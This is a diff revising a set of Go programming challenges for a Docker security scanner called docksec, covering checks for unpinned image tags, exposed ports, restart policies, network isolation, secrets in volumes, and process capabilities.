@@ -4,9 +4,16 @@ These challenges are based on the actual codebase. Each one extends docksec with
 
 Start with Level 1 if you're new to the codebase. Work through them sequentially because later challenges build on earlier concepts.
 
+The Go snippets compile against the Docker SDK version in `go.mod`. The types come from the packages below `github.com/docker/docker/api/types`: `network.ListOptions` is in `api/types/network`, `container.InspectResponse` in `api/types/container`, and so on.
+
 ## Level 1: Add Simple Checks
 
-These challenges teach you the analyzer pattern without requiring deep Docker or security knowledge.
+These challenges teach you the analyzer pattern without requiring deep Docker or security knowledge. "Adding a New Container Check" in [03-IMPLEMENTATION.md](./03-IMPLEMENTATION.md) explains the steps that every check needs.
+
+Run `go test ./...` after each one. A new check changes what the existing tests see, and they tell you what is left to do:
+
+- `TestAnalyzers_SeverityMatchesControl` wants to see every CIS control you list in `Controls()` reported at least once, with the severity from the registry.
+- `TestFixtures_MatchReadme` counts the findings of every file in `tests/testdata/`. If a number changes, it prints the new row for the table in the README there.
 
 ### Challenge 1.1: Detect :latest Image Tags
 
@@ -14,75 +21,83 @@ These challenges teach you the analyzer pattern without requiring deep Docker or
 Add a check that flags containers running images with the `:latest` tag or no tag at all.
 
 **Why it matters:**
-`docker run nginx` pulls nginx:latest. Tomorrow's nginx:latest might be completely different. Version pinning prevents surprise breakage and security regressions.
+`docker run nginx` runs nginx:latest. Tomorrow's nginx:latest might be completely different. Version pinning prevents surprise breakage and security regressions.
 
-Real incident: In 2019, Docker Hub compromise meant `:latest` tags pointed to backdoored images for several hours. Pinned versions were unaffected.
+A tag is a label, and whoever can push to the repository can move it. In April 2019, Docker found that somebody had been in a Docker Hub database with the data of about 190,000 accounts, including access tokens for the GitHub and Bitbucket repositories of some users. According to Docker, no official image was changed. But with access like that, an attacker can put anything behind a tag you already use. A digest such as `nginx@sha256:...` always means the same image.
 
 **Where to start:**
 File: `internal/analyzer/container.go`
 
-Look at `checkPrivileged()` method (lines 72-86). Your check follows the same pattern:
+Look at the `checkPrivileged()` method. Your check follows the same pattern:
 ```go
+// internal/analyzer/container.go
 func (a *ContainerAnalyzer) checkImageTag(
     target finding.Target,
-    info types.ContainerJSON,
+    info container.InspectResponse,
 ) finding.Collection {
-    // Your code here
-    // Hint: info.Config.Image contains the full image reference
-    // Examples: "nginx:latest", "postgres:13.4", "redis" (no tag)
+    // info.Config.Image is the name the container was started with:
+    // "nginx:latest", "postgres:17.5", or "redis" (no tag)
+    return nil
 }
 ```
 
 **Implementation steps:**
 
-1. Check if image string ends with `:latest`
-2. Check if image has no `:` character (defaults to :latest)
-3. Create finding using benchmark.Get("5.27") for CIS control
-4. Add call to this method in `analyzeContainer()` around line 60
-5. Test: `docker run -d --name test nginx:latest && docksec scan`
+1. Parse the image name with `reference.ParseNormalizedNamed`. `checkLatestTag` in `dockerfile.go` shows how to tell a missing tag, a tag, and a digest apart
+2. Create a finding if there is no tag or if the tag is `latest`, unless there is a digest
+3. Use the rule ID `DS-LATEST-TAG`, the same as for Dockerfiles. No CIS control covers this. Control 5.28 sounds similar, but it is about pulling an image before you run it
+4. Add call to this method in `analyzeContainer()`
+5. Test: `docker create --name test nginx:latest && docksec scan --target containers --include-container test`
+
+`docker create` is enough, because docksec looks at stopped containers too.
 
 **Expected output:**
 ```
-[MEDIUM] Container uses :latest tag
-  Container: test
-  CIS Control: 5.27
-  Description: Using :latest makes image version unpredictable...
+[MEDIUM  ] Container runs an image without a fixed version: nginx:latest
+           Target: container:test (3f1c2a9b8d7e)
+           The image behind this name changes over time. The next
+           container started from it can run different software.
+           Fix: Use a version tag or a digest, such as nginx:1.29.1 or
+                nginx@sha256:...
 ```
 
 **Hints:**
-- Use `strings.HasSuffix()` and `strings.Contains()`
 - Empty tag defaults to `:latest`, so `nginx` and `nginx:latest` are equivalent
-- Don't flag `nginx@sha256:abc123...` (digest pinning is good)
+- Searching for a `:` is not enough. `registry.example.com:5000/nginx` has one, but no tag
+- Don't flag `nginx@sha256:abc123...` (digest pinning is good). In `nginx:latest@sha256:abc123...` the digest decides as well
 
 **Going deeper:**
-After basic implementation works, handle edge cases:
-- Multi-arch manifests: `nginx:latest@sha256:...` has latest tag but digest pinned
-- Private registries: `registry.example.com:5000/nginx:latest`
-- Official images: `nginx` vs `library/nginx` vs `docker.io/library/nginx`
+- `docker run 3f1c2a9b8d7e` starts an image by its ID. Make sure your check does not take the ID for a name without a tag
+- `info.Image` is the ID of the image the container really runs. Compare it with the ID the tag has now (`InspectImage`), and you find containers that still run an old build
 
 ### Challenge 1.2: Check for Exposed Sensitive Ports
 
 **What to build:**
-Flag containers with published ports in sensitive ranges (like 22, 3389, 5432).
+Flag containers that publish ports like 22, 3389, or 5432 on every network interface of the host.
 
 **Why it matters:**
-Accidentally exposing SSH (22) or RDP (3389) to 0.0.0.0 is common. Automated scanners find these in minutes.
+`docker run -p 5432:5432 postgres` opens the database to everybody who can reach the host, not only to the host itself. A firewall managed with `ufw` does not help, because Docker diverts the traffic before those rules see it.
 
-Real example: In 2020, 45,000+ Docker hosts exposed port 2375 (Docker API) to the internet. Attackers used them for cryptomining.
+Automated scanners find open ports quickly. In October 2019, researchers at Unit 42 described Graboid, a worm that mined cryptocurrency on more than 2,000 Docker hosts. It got in through Docker API ports that were open to the internet.
 
 **Where to start:**
 File: `internal/analyzer/container.go`
 
-Container port bindings are in `info.NetworkSettings.Ports`. This is a map where keys are container ports and values are host bindings.
+`info.HostConfig.PortBindings` has the bindings somebody asked for. This is a map where keys are container ports and values are host bindings.
 ```go
+// internal/analyzer/container.go
 func (a *ContainerAnalyzer) checkExposedPorts(
     target finding.Target,
-    info types.ContainerJSON,
+    info container.InspectResponse,
 ) finding.Collection {
-    // Your code here
-    // Hint: info.NetworkSettings.Ports is map[nat.Port][]nat.PortBinding
+    // info.HostConfig.PortBindings is a map[nat.Port][]nat.PortBinding.
+    // For the port "5432/tcp", port.Int() returns 5432.
+    // A binding has a HostIP and a HostPort.
+    return nil
 }
 ```
+
+`info.NetworkSettings.Ports` looks similar, but it has what a running container got. It is empty for a stopped container, and a port that is open on all interfaces is in there twice, once for IPv4 and once for IPv6.
 
 **Sensitive ports to check:**
 - 22 (SSH)
@@ -98,102 +113,94 @@ func (a *ContainerAnalyzer) checkExposedPorts(
 
 1. Create `internal/rules/ports.go` with sensitive ports map:
 ```go
-   var SensitivePorts = map[int]string{
-       22: "SSH",
-       23: "Telnet",
-       // ... rest
-   }
+// internal/rules/ports.go
+var SensitivePorts = map[int]string{
+    22: "SSH",
+    23: "Telnet",
+    // ... rest
+}
 ```
 
-2. Iterate over `info.NetworkSettings.Ports`
-3. Parse port number from nat.Port (format: "8080/tcp")
-4. Check if HostIP is "0.0.0.0" or empty (empty means all interfaces)
-5. Create finding if port is sensitive and exposed to all interfaces
+2. Iterate over `info.HostConfig.PortBindings` and look up `port.Int()`
+3. Report every binding with an empty `HostIP`, `0.0.0.0`, or `::`. All three mean all interfaces. `checkPorts` in `compose.go` shows how to recognize the last two
+4. Use CIS control 5.14, and add it to `Controls()`
+5. The registry rates 5.14 as MEDIUM. If you want your findings to be HIGH, change it in `internal/benchmark/controls.go` as well
 
 **Expected output:**
 ```
-[HIGH] Sensitive port exposed to all interfaces
-  Container: database
-  Port: 5432 (PostgreSQL) -> 0.0.0.0:5432
-  Remediation: Bind to localhost only: docker run -p 127.0.0.1:5432:5432
+[HIGH    ] PostgreSQL port 5432/tcp is open to every network of the host
+           Target: container:test (3f1c2a9b8d7e)
+           Binding to 0.0.0.0 exposes containers on all network
+           interfaces. Bind to specific interfaces to reduce exposure.
+           Fix: Bind to specific interface: docker run -p
+                127.0.0.1:8080:80 <image>
+           CIS: 5.14 - Ensure that incoming container traffic is bound to a specific host interface
 ```
 
 **Hints:**
-- `nat.Port` format is "3306/tcp" or "53/udp"
-- Use `strconv.Atoi()` to parse port number
-- HostIP "0.0.0.0" means all interfaces, empty string also means all interfaces
-- Binding to 127.0.0.1 limits access to local machine only
+- The container port says what the service is. `-p 15432:5432` is still PostgreSQL
+- Put the port into the title. Two findings with the same title and target get the same ID
+- Go iterates over a map in random order. Sort the ports, so that two scans print the same report
 
 **Going deeper:**
-- Check for port ranges: `-p 8000-9000:8000-9000` exposes 1000 ports
-- Detect IPv6 exposures: `::` is IPv6 equivalent of `0.0.0.0`
-- Kubernetes consideration: ClusterIP services don't show in container ports
+- Check for port ranges: `-p 8000-9000:8000-9000` becomes 1,001 entries in the map. One finding for all of them is enough
+- A container with `--network host` has no bindings, and all its ports are open. What can you say about them from `info.Config.ExposedPorts`?
 
-### Challenge 1.3: Find Containers Without Resource Limits
+### Challenge 1.3: Find Unlimited Restarts
 
 **What to build:**
-Check if containers have memory and CPU limits set.
+Flag containers that Docker restarts without a limit.
 
 **Why it matters:**
-Container without memory limit can consume all host RAM. One runaway Node.js process can kill every container on the host.
+With `--restart=always`, Docker starts a crashed container again, no matter how often it crashes. That keeps the service up, but it also hides that something is wrong. And it helps an attacker whose exploit works one time in fifty: the other 49 attempts only crash a process that Docker starts again.
 
-Real incident: Kubernetes cluster at Shopify took down production because one pod without memory limits leaked 64GB, triggered OOM killer that killed critical system pods.
+Docker waits a little longer after each crash, from 100 milliseconds up to one minute. That slows the loop down, but it does not end it. CIS control 5.15 recommends `on-failure:5`.
 
 **Where to start:**
-Resource limits are in `info.HostConfig.Memory` and `info.HostConfig.NanoCpus`.
+The policy is in `info.HostConfig.RestartPolicy`.
 ```go
-func (a *ContainerAnalyzer) checkResourceLimits(
+// internal/analyzer/container.go
+func (a *ContainerAnalyzer) checkRestartPolicy(
     target finding.Target,
-    info types.ContainerJSON,
+    info container.InspectResponse,
 ) finding.Collection {
-    var findings finding.Collection
-    
-    // Memory limit
-    if info.HostConfig.Memory == 0 {
+    policy := info.HostConfig.RestartPolicy
+
+    switch policy.Name {
+    case container.RestartPolicyAlways, container.RestartPolicyUnlessStopped:
         // Create finding
+    case container.RestartPolicyOnFailure:
+        // policy.MaximumRetryCount is the limit, and 0 means there is none
     }
-    
-    // CPU limit
-    if info.HostConfig.NanoCpus == 0 {
-        // Create finding
-    }
-    
-    return findings
+
+    return nil
 }
 ```
 
 **Implementation steps:**
 
-1. Check `Memory` field (in bytes, 0 means unlimited)
-2. Check `NanoCpus` field (1 CPU = 1e9 nanocpus, 0 means unlimited)
-3. Create separate findings for each missing limit
-4. Use CIS control 5.10 for memory, 5.11 for CPU
+1. Report `always`, `unless-stopped`, and `on-failure` with no limit or one above 5
+2. Use CIS control 5.15 with severity LOW, as in the registry, and add it to `Controls()`
+3. Run the tests. `secure-container.json` in `tests/testdata/containers/` has the policy `unless-stopped`, so your check finds something in the container that is meant to be an example. Give it `on-failure` with a `MaximumRetryCount` of 5
 
 **Expected output:**
 ```
-[MEDIUM] Container has no memory limit
-  Container: web-app
-  CIS Control: 5.10
-  Current: unlimited
-  Remediation: docker run --memory=512m ...
-
-[MEDIUM] Container has no CPU limit
-  Container: web-app
-  CIS Control: 5.11
-  Current: unlimited
-  Remediation: docker run --cpus=1.5 ...
+[LOW     ] Ensure that the 'on-failure' container restart policy is set to '5'
+           Target: container:test (3f1c2a9b8d7e)
+           Unlimited restart attempts can mask underlying issues and
+           enable denial of service. Limit restart attempts.
+           Fix: Set restart policy: docker run --restart=on-failure:5
+                <image>
+           CIS: 5.15 - Ensure that the 'on-failure' container restart policy is set to '5'
 ```
 
 **Hints:**
-- `Memory` is in bytes: 512MB = 536870912
-- `NanoCpus` uses scientific notation: 2 CPUs = 2000000000
-- Some platforms set minimum limits automatically (check MemoryReservation too)
-- CPU shares vs CPU quota: different controls, both matter
+- A container without a policy has the name `no` or an empty one. Both are fine
+- LOW is right here. `on-failure` does not start a container after a reboot, so many services need `unless-stopped`, and only their owner can decide whether that is worth it
 
 **Going deeper:**
-- Check MemorySwap (should be same as Memory or containers can swap to disk)
-- Check CPUShares (relative weights between containers)
-- Validate limits are reasonable (1MB memory limit will crash immediately)
+- Check compose files as well: `restart`, and `deploy.restart_policy` with `condition` and `max_attempts`
+- `info.RestartCount` says how often it has happened already. A container that was restarted 4,000 times deserves more attention than its policy
 
 ## Level 2: Build New Analyzers
 
@@ -205,21 +212,44 @@ These challenges require understanding Docker APIs and file parsing.
 New analyzer that checks Docker network configurations for security issues.
 
 **Security issues to detect:**
-- Default bridge network usage (containers can talk to each other)
-- Networks without encryption
-- Networks with IPv6 enabled (often forgotten and unmonitored)
-- Custom networks without proper IPAM configuration
+- Containers on the default bridge that can talk to each other
+- Swarm overlay networks without encryption
 
 **Why it matters:**
-Docker's default bridge network has no isolation between containers. Compromised container can pivot to others on same network.
+On the default bridge, every container can reach every port of the others. A compromised container can pivot from there.
 
-Real attack: 2018 Tesla Kubernetes cryptojacking used container networking to spread between pods, eventually compromising admin credentials.
+Kinsing, a cryptomining malware that Aqua Security described in 2020, does exactly that. It gets in through an open Docker API port. A script then collects SSH keys and known hosts, and tries to spread to other containers and machines.
 
 **Where to start:**
-Create `internal/analyzer/network.go`.
-
-The pattern:
+The analyzer needs two new requests. `internal/docker/client.go` is the only file that talks to the SDK, so add them there:
 ```go
+// internal/docker/client.go
+func (c *Client) ListNetworks(ctx context.Context) ([]network.Summary, error) {
+    listCtx, cancel := context.WithTimeout(ctx, config.DefaultTimeout)
+    defer cancel()
+
+    networks, err := c.api.NetworkList(listCtx, network.ListOptions{})
+    if err != nil {
+        return nil, fmt.Errorf("listing networks: %w", err)
+    }
+    return networks, nil
+}
+
+func (c *Client) InspectNetwork(ctx context.Context, networkID string) (network.Inspect, error) {
+    inspectCtx, cancel := context.WithTimeout(ctx, config.InspectTimeout)
+    defer cancel()
+
+    info, err := c.api.NetworkInspect(inspectCtx, networkID, network.InspectOptions{})
+    if err != nil {
+        return network.Inspect{}, fmt.Errorf("inspecting network %s: %w", networkID, err)
+    }
+    return info, nil
+}
+```
+
+Then create `internal/analyzer/network.go`. It works like the container analyzer:
+```go
+// internal/analyzer/network.go
 type NetworkAnalyzer struct {
     client *docker.Client
 }
@@ -232,248 +262,257 @@ func (a *NetworkAnalyzer) Name() string {
     return "network"
 }
 
+func (a *NetworkAnalyzer) Controls() []string {
+    return []string{"2.2", "7.3"}
+}
+
 func (a *NetworkAnalyzer) Analyze(ctx context.Context) (finding.Collection, error) {
     networks, err := a.client.ListNetworks(ctx)
     if err != nil {
         return nil, err
     }
-    
+
     var findings finding.Collection
-    for _, network := range networks {
-        findings = append(findings, a.checkNetwork(network)...)
+    var failures []error
+    for _, n := range networks {
+        info, err := a.client.InspectNetwork(ctx, n.ID)
+        if err != nil {
+            failures = append(failures, err)
+            continue
+        }
+        findings = append(findings, a.checkNetwork(info)...)
     }
-    
-    return findings, nil
+    return findings, errors.Join(failures...)
 }
-```
-
-**Docker SDK calls you'll need:**
-```go
-// List all networks
-client.NetworkList(ctx, types.NetworkListOptions{})
-
-// Inspect specific network
-client.NetworkInspect(ctx, networkID, types.NetworkInspectOptions{})
 ```
 
 **Checks to implement:**
 
-1. **Default bridge detection:**
-   - Network name is "bridge" and Driver is "bridge"
-   - Finding: Recommend user-defined networks with `--network` flag
+1. **Default bridge (CIS 2.2):**
+   - Every host has a network named `bridge`, so its existence is not a problem
+   - Report it if containers are connected to it and `Options["com.docker.network.bridge.enable_icc"]` is not `"false"`
 
-2. **Encryption check:**
-   - User-defined overlay networks (Driver == "overlay")
-   - Check Options["encrypted"] != "true"
-   - Finding: Enable encryption with `docker network create --opt encrypted`
-
-3. **IPv6 enabled:**
-   - Check EnableIPv6 == true
-   - Finding: IPv6 often bypasses firewalls, ensure proper rules
+2. **Encryption check (CIS 7.3):**
+   - Networks with the driver `overlay`
+   - Report them if `Options` has no key named `encrypted`. Do not look at the value: `docker network create --opt encrypted` stores an empty one
+   - `Ingress` marks the network that Swarm creates by itself, without encryption. Decide whether to report it
 
 **Implementation steps:**
 
-1. Create analyzer file following pattern above
-2. Add to `buildAnalyzers()` in scanner.go when target is "networks"
-3. Add network target to CLI flags
-4. Add CIS controls for network security (2.1 section)
-5. Test with: `docker network ls && docksec scan --target networks`
+1. Add the two client methods and the analyzer
+2. Add a `TargetNetwork` type in `internal/finding/finding.go`
+3. Add the target name to `targetNames` in `internal/config/config.go`, with a `ShouldScanNetworks()` method like the ones for the other targets
+4. Add to `buildAnalyzers()` in scanner.go when `ShouldScanNetworks()` is true, and name the target in the help text of `--target`
+5. Teach the fake daemon in `internal/docker/dockertest` to answer `GET /{version}/networks` and `GET /{version}/networks/{id}`
+6. Test with: `docksec scan --target networks`
 
 **Expected output:**
 ```
-[MEDIUM] Containers using default bridge network
-  Network: bridge
-  Containers: web-1, web-2, db-1
-  CIS Control: 2.1
-  Remediation: Create user-defined network: docker network create --driver bridge app-network
+[MEDIUM  ] Ensure network traffic is restricted between containers on the default bridge
+           Target: network:bridge (7d1c5a2f9e4b)
+           These containers can reach every port of each other: db, web
+           Fix: Run the Docker daemon with --icc=false flag: dockerd
+                --icc=false. Use docker network or links for explicit
+                container communication.
+           CIS: 2.2 - Ensure network traffic is restricted between containers on the default bridge
 ```
 
 **Hints:**
-- Network inspect shows which containers are connected
-- Some networks are system managed (ingress, docker_gwbridge) - filter these
-- Network driver determines features (bridge vs overlay vs macvlan)
+- The list of networks comes without the connected containers. Only `InspectNetwork` fills in `Containers`
+- `Containers` is a map. Sort the names before you print them
 
 **Going deeper:**
-- Check for network overlap with host subnets (routing conflicts)
-- Validate IPAM configuration prevents IP exhaustion
-- Detect networks exposed via published ports without firewall rules
+- Containers on the same user-defined network reach each other as well. Find networks that connect containers of different Compose projects. The label `com.docker.compose.project` names the project
+- Report networks with `EnableIPv6` as INFO. Firewall rules written for IPv4 do not cover them
 
 ### Challenge 2.2: Add Volume Security Analyzer
 
 **What to build:**
-Analyzer checking Docker volumes for sensitive data exposure and improper permissions.
+Analyzer checking Docker volumes for secrets and leftovers.
 
 **Security checks:**
-- Anonymous volumes (not managed, persist after container removal)
-- Volumes containing secrets or credentials
-- Volumes with world-readable permissions
+- Files that contain credentials
+- Anonymous volumes that no container uses anymore
 - Volumes mounted in multiple containers (unintended sharing)
 
 **Why it matters:**
-Docker volumes persist data outside container filesystem. Deleted container leaves volume behind with potentially sensitive data.
-
-Real problem: AWS found 2000+ publicly accessible Docker volumes containing database credentials and API keys from abandoned containers.
+Docker volumes persist data outside container filesystem. `docker rm` leaves the volume behind with everything the application wrote into it: database files, private keys, session tokens. An anonymous volume has 64 random characters for a name, so nobody remembers later what is in it.
 
 **Where to start:**
-Create `internal/analyzer/volume.go`.
+Two more methods in `internal/docker/client.go`:
 ```go
-func (a *VolumeAnalyzer) Analyze(ctx context.Context) (finding.Collection, error) {
-    volumes, err := a.client.VolumeList(ctx, filters.Args{})
+// internal/docker/client.go
+func (c *Client) ListVolumes(ctx context.Context) ([]*volume.Volume, error) {
+    listCtx, cancel := context.WithTimeout(ctx, config.DefaultTimeout)
+    defer cancel()
+
+    response, err := c.api.VolumeList(listCtx, volume.ListOptions{})
     if err != nil {
-        return nil, err
+        return nil, fmt.Errorf("listing volumes: %w", err)
     }
-    
-    var findings finding.Collection
-    for _, vol := range volumes.Volumes {
-        // Inspect volume
-        // Check mountpoint permissions
-        // Scan for secrets in volume data
-        // Check usage (anonymous vs named)
+    return response.Volumes, nil
+}
+
+func (c *Client) ListContainersUsing(ctx context.Context, volumeName string) ([]container.Summary, error) {
+    listCtx, cancel := context.WithTimeout(ctx, config.DefaultTimeout)
+    defer cancel()
+
+    containers, err := c.api.ContainerList(listCtx, container.ListOptions{
+        All:     true,
+        Filters: filters.NewArgs(filters.Arg("volume", volumeName)),
+    })
+    if err != nil {
+        return nil, fmt.Errorf("listing containers with volume %s: %w", volumeName, err)
     }
-    
-    return findings, nil
+    return containers, nil
 }
 ```
 
-**Docker SDK calls:**
+Then create `internal/analyzer/volume.go`. The part that reads the files is the delicate one:
 ```go
-// List volumes
-client.VolumeList(ctx, filters.Args{})
+// internal/analyzer/volume.go
+const maxFileSize = 1 << 20
 
-// Inspect volume (get mountpoint path)
-client.VolumeInspect(ctx, volumeID)
+func findSecrets(mountpoint string) ([]string, error) {
+    root, err := os.OpenRoot(mountpoint)
+    if err != nil {
+        return nil, err
+    }
+    defer root.Close()
 
-// Find containers using volume
-client.ContainerList(ctx, types.ContainerListOptions{
-    Filters: filters.NewArgs(filters.Arg("volume", volumeName)),
-})
+    var paths []string
+    files := root.FS()
+    err = fs.WalkDir(files, ".", func(path string, entry fs.DirEntry, err error) error {
+        if err != nil || !entry.Type().IsRegular() {
+            return err
+        }
+        info, err := entry.Info()
+        if err != nil || info.Size() > maxFileSize {
+            return err
+        }
+        content, err := fs.ReadFile(files, path)
+        if err != nil {
+            return err
+        }
+        if len(rules.DetectSecrets(string(content))) > 0 {
+            paths = append(paths, path)
+        }
+        return nil
+    })
+    return paths, err
+}
 ```
+
+**Why `os.OpenRoot`:** a container can write whatever it wants into its volume, including a symlink to `/etc/shadow`. docksec has to run as root to read volumes, so it could follow that link. A file system from `os.OpenRoot` refuses every path that leads out of the directory.
 
 **Checks to implement:**
 
-1. **Anonymous volumes:**
-   - Name is hex string (64 chars)
-   - No labels
-   - Not referenced in any compose file
-
-2. **Permission checks:**
-   - Read volume mountpoint: `/var/lib/docker/volumes/<name>/_data`
-   - Check directory mode with `os.Stat()`
-   - Flag if world-readable (mode & 0004)
-
-3. **Secret scanning:**
-   - Recursively scan volume files
-   - Use existing `rules.DetectSecrets()` on file contents
-   - Limit scan to text files under 1MB
-
-4. **Shared volumes:**
-   - Check if multiple containers mount same volume
-   - Flag as potential unintended data sharing
-
-**Implementation steps:**
-
-1. Create analyzer with volume listing
-2. Implement permission checking using os.Stat
-3. Add recursive file scanner for secrets (careful: volumes can be huge)
-4. Add container cross-reference to find shared volumes
-5. Handle permission errors gracefully (volumes may not be readable)
+1. **Secrets (HIGH):** one finding per file, with the path as its location
+2. **Anonymous volumes (LOW):** Docker gives them the label `com.docker.volume.anonymous`. Report those that `ListContainersUsing` finds no container for
+3. **Shared volumes (INFO):** more than one container. This is often intended, so it is a hint and not an alarm
 
 **Expected output:**
 ```
-[HIGH] Volume contains potential secrets
-  Volume: postgres_data
-  File: /var/lib/docker/volumes/postgres_data/_data/pg_hba.conf
-  Secret Type: Password
-  Remediation: Use Docker secrets instead of files in volumes
-
-[MEDIUM] Anonymous volume detected
-  Volume: a4f32bc8d3e9f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6
-  Containers: none (orphaned)
-  Remediation: Remove with docker volume rm or use named volumes
+[HIGH    ] Volume contains AWS Access Key ID
+           Target: volume:data
+           Location: /var/lib/docker/volumes/data/_data/app.env
 ```
 
 **Hints:**
-- Volume mountpoint requires root access on host, handle permission denied
-- Don't scan binary files (check file extension and magic bytes)
-- Anonymous volume names are SHA256 hashes (64 hex chars)
-- Some volumes are managed by plugins (check Driver field)
+- `vol.Mountpoint` is the directory on the host. Only root can read it, and with a remote `DOCKER_HOST` it is on another machine. Return the error, and the report lists the volume under "Not scanned". An empty result would say that the volume is clean
+- Volumes from plugins may have no directory at all (check `Driver`)
+- None of this is a CIS control, so `Controls()` returns nil, and the rule IDs start with `DS-`
 
 **Going deeper:**
-- Integrate with cloud provider APIs to check volume encryption at rest
-- Check volume drivers for security (local vs cloud storage plugins)
-- Detect volumes mounted from untrusted sources (NFS, CIFS)
+- A database volume can have a million files. Set a limit, and report when you reach it
+- Volumes can be network shares. Look at `vol.Options` for `type: nfs` and `type: cifs`
 
 ### Challenge 2.3: Runtime Behavior Analyzer
 
 **What to build:**
-Analyzer that monitors container runtime behavior and detects anomalies.
+Analyzer that looks at the processes in a container, not at its configuration.
 
 **What to detect:**
+- Processes with more capabilities than the container was given (from /proc/<pid>/status)
 - Processes running as root inside container
-- Processes with unexpected capabilities (from /proc/<pid>/status)
-- Network connections to suspicious IPs/ports
-- File writes to sensitive paths
+- Network connections to unexpected addresses
 
 **Why it matters:**
-Static analysis catches build-time issues. Runtime analysis catches active exploitation.
+`docker inspect` tells you how a container was started, not what happened since. `docker exec --privileged web sh` starts a shell with every capability, and `docker inspect web` still says `"Privileged": false`.
 
-Real use case: Kubernetes runtime security tools like Falco detect crypto miners by watching for processes with names like "xmrig" or CPU usage spikes.
+Runtime security tools like Falco watch for what processes do. One of its rules detects crypto miners by looking for `stratum+tcp` in the command line, because that is how miners connect to their pool.
 
 **Where to start:**
-This is advanced. You'll need to:
-1. List container processes using `/proc` filesystem
-2. Read process capabilities from `/proc/<pid>/status`
-3. Monitor network connections from `/proc/net/tcp`
-4. Track file operations (requires inotify or BPF)
-
-**Implementation:**
+Docker can list the processes of a container. The IDs it returns are the ones on the host:
 ```go
-func (a *RuntimeAnalyzer) Analyze(ctx context.Context) (finding.Collection, error) {
-    containers, _ := a.client.ListContainers(ctx, true)
-    
-    var findings finding.Collection
-    for _, c := range containers {
-        // Get container PID namespace
-        inspect, _ := a.client.InspectContainer(ctx, c.ID)
-        pid := inspect.State.Pid
-        
-        // Read /proc/<pid>/status for capabilities
-        // Read /proc/<pid>/net/tcp for network connections
-        // Check process user (UID 0 = root)
+// internal/docker/client.go
+func (c *Client) ListProcesses(ctx context.Context, containerID string) ([]string, error) {
+    topCtx, cancel := context.WithTimeout(ctx, config.InspectTimeout)
+    defer cancel()
+
+    top, err := c.api.ContainerTop(topCtx, containerID, []string{"-eo", "pid"})
+    if err != nil {
+        return nil, fmt.Errorf("listing processes of %s: %w", containerID, err)
     }
-    
-    return findings, nil
+
+    var pids []string
+    for _, process := range top.Processes {
+        pids = append(pids, process[0])
+    }
+    return pids, nil
 }
 ```
 
-**Challenges within the challenge:**
+The kernel shows the capabilities of each process in `/proc`. [01-CONCEPTS.md](./01-CONCEPTS.md) explains how to read the mask:
+```go
+// internal/analyzer/runtime.go
+const capSysAdmin = 21
 
-1. **Process enumeration:**
-   - Container processes are in host's PID namespace
-   - Find container's root PID from inspect
-   - Walk `/proc/<pid>/task/` for threads
+func effectiveCapabilities(pid string) (uint64, error) {
+    status, err := os.ReadFile("/proc/" + pid + "/status")
+    if err != nil {
+        return 0, err
+    }
+    for line := range strings.Lines(string(status)) {
+        if mask, isCapEff := strings.CutPrefix(line, "CapEff:"); isCapEff {
+            return strconv.ParseUint(strings.TrimSpace(mask), 16, 64)
+        }
+    }
+    return 0, fmt.Errorf("process %s: no CapEff line", pid)
+}
 
-2. **Capability parsing:**
-   - `/proc/<pid>/status` has CapEff line (hex bitmask)
-   - Convert hex to capability names using existing rules.Capabilities map
-   - Flag unexpected capabilities (SYS_ADMIN in web server?)
+func hasCapability(mask uint64, number int) bool {
+    return mask&(1<<number) != 0
+}
+```
 
-3. **Network monitoring:**
-   - `/proc/<pid>/net/tcp` shows open connections
-   - Parse hex IP addresses and ports
-   - Flag connections to known bad IPs or unusual ports
+**Implementation steps:**
+
+1. Add a target named `runtime`, the same way as in Challenge 2.1
+2. List the running containers with `ListContainers(ctx, false)`. A stopped one has no processes
+3. Make sure a process belongs to the container: `/proc/<pid>/cgroup` contains the container ID
+4. Report capabilities that the container was not started with. The others are findings of the container analyzer already. Every entry in `internal/rules/capabilities.go` has the number of its capability in the comment above it
+5. Read the user from the `Uid:` line of `/proc/<pid>/status`
+
+**Try it:**
+```bash
+docker run -d --rm --name web alpine:3.22 sleep 300
+docker exec -d --privileged web sleep 200
+docksec scan --target runtime
+docker stop web
+```
+
+The first `sleep` has the mask `a80425fb`, the second one `1ffffffffff`.
 
 **Hints:**
-- You'll need to exec into container or read host's /proc
-- Container PID in inspect is host PID, not container's PID 1
-- Capability mask is 64-bit hex, parse with strconv.ParseUint
-- Network monitoring creates race conditions (connections are transient)
+- Step 3 is not optional. With a remote `DOCKER_HOST`, the process IDs belong to the other machine, and `/proc` shows you unrelated processes of yours
+- A process can end between the two calls. `os.ErrNotExist` is not a failure
+- Some files need root, such as the links in `/proc/<pid>/ns` of other users' processes. "Permission denied" means that you do not know. Don't report it as "isolated"
+- `/proc/<pid>/net/tcp` has addresses in hexadecimal with the bytes reversed: `0100007F:1F90` is 127.0.0.1:8080
 
 **Going deeper:**
-- Use BPF/eBPF for low-overhead syscall monitoring
-- Integrate with threat intel feeds for IP reputation
-- Detect container escape attempts (suspicious syscalls)
-- Monitor file descriptor leaks and resource exhaustion
+- A scan sees only the moment it runs in. eBPF programs see every system call, which is how Falco works
+- Compare the processes of a container with its `Entrypoint` and `Cmd`. A shell in a container that runs nginx is worth a look
 
 ## Level 3: Advanced Features
 
@@ -484,834 +523,439 @@ These challenges add significant functionality and require architectural changes
 **What to build:**
 Auto-generate shell scripts that fix detected issues.
 
+**Why it matters:**
+Showing the problem is good. Showing how to fix it is better. Most settings of a container cannot be changed, so a fix means replacing it, and people forget half the options when they do that by hand.
+
 **Example:**
-Finding: "Container running with --privileged"
+Finding: "Ensure that privileged containers are not used"
 Generated script:
 ```bash
-#!/bin/bash
-# Fix for container 'web-1': Remove privileged flag
+# Generated by docksec. Read it before you run it.
+docker stop 'web-1'
+docker rename 'web-1' 'web-1-old'
+docker run --detach --name 'web-1' --cap-drop=ALL --volume '/srv/app:/app:ro' 'nginx:1.29'
 
-# Stop container
-docker stop web-1
-
-# Get current run command
-docker inspect web-1 --format='{{.Config.Cmd}}'
-
-# Recreate without --privileged
-docker run -d \
-  --name web-1 \
-  --network bridge \
-  --volume /app:/app \
-  nginx:1.21.3
-
-docker rm web-1  # Remove old container
+# When web-1 works:
+# docker rm 'web-1-old'
 ```
 
-**Why it matters:**
-Showing the problem is good. Showing how to fix it is better. Auto-generated scripts reduce time from finding to remediation.
+The order matters. Only one container can have the name `web-1`, so the old one has to give it up first. Renaming it is better than removing it, because it is your way back if the new one does not start.
 
 **Where to start:**
-Add `GenerateRemediation()` method to each finding type.
-
